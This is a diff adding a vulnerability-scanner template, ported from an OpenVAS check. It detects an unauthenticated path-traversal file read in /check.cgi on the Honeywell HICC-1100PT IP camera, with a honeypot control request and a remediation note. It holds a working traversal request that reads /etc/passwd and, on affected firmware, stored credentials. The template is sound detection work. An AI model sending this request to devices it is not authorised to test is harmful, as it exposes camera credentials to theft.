@@ -1,0 +1,95 @@
+# Honeywell IP camera (HICC-1100PT) — local file inclusion in check.cgi
+#
+# The web interface of the Honeywell HICC-1100PT IP camera serves any file of the device through the
+# file parameter of /check.cgi, with no login: path traversal reads /etc/passwd and, on those
+# firmwares, the stored camera credentials. No CVE is assigned.
+#
+# Detection (QoD 75): GET /check.cgi?file=../../../../../../../../../../../../../../../etc/passwd (15 levels,
+# sent verbatim over tcp_connect so the dots survive) must return a root account line
+# root:<x>:0:0: . A control request for the same traversal to a random file name must NOT return
+# one (a service that answers every request with a password file is a honeypot, not this bug).
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_honeywell_ip_camera_lfi_n_cred_disc_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control (honeypot rejection) and an exact account-line
+# pattern instead of a loose file-content match.
+uid: 1da15e63-396c-4e04-b50b-3a8e21567466
+name: "Honeywell IP camera check.cgi local file inclusion"
+description: |
+  Detects the unauthenticated local file inclusion in /check.cgi of the Honeywell HICC-1100PT IP
+  camera, whose file parameter is opened without restricting it to a directory.
+
+  The test requests /check.cgi with the file parameter set to a traversal to /etc/passwd, sent verbatim
+  over a raw connection, and reports the finding when the reply holds a root account line of that file.
+  A control request that asks for a random non-existent file through the same traversal must not return
+  such a line, which rules out services that answer everything with a password file. The camera's files
+  are only read.
+cves: []
+severity: critical
+category: file-read
+confidence_base: 0.30
+tags: [honeywell, ip-camera, embedded, lfi, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# References: OpenVAS/Greenbone NASL 2016/gb_honeywell_ip_camera_lfi_n_cred_disc_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis-" + rand_hex(6) + ".conf" }
+    store_as: q
+
+  - id: init-lfi
+    action: set_var
+    var_name: lfi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: lfi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /check.cgi?file=../../../../../../../../../../../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: lfi
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'lfi.connected == true && type_of(lfi.banner) == "string" && ereg("root:[^:\\r\\n]*:0:0:", lfi.banner)'
+    send: "GET /check.cgi?file=../../../../../../../../../../../../../../../etc/{{q.ctl}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  # The verdict is computed here so the account line (it can hold a password hash) is never copied into
+  # the finding: the match below reads a plain boolean.
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'lfi.connected == true && ctl.connected == true && type_of(lfi.banner) == "string" && type_of(ctl.banner) == "string"'
+    code: |
+      #{ ok: ereg("root:[^:\\r\\n]*:0:0:", lfi.banner) && !ereg("root:[^:\\r\\n]*:0:0:", ctl.banner) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Honeywell IP camera check.cgi local file inclusion"
+        description: "The file parameter of /check.cgi on this camera accepted a traversal to /etc/passwd and returned a root account line, while the same traversal to a random file name returned none: any file of the camera, including its stored credentials, can be read without a login."
+        remediation: "Install a firmware update from the vendor if one exists, otherwise remove the camera from untrusted networks and restrict access to its web interface; change the camera passwords after exposure."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /check.cgi?file=<15 x ../>etc/passwd on port {{port}} returned a root account line; a random file name did not"
+      stop: true
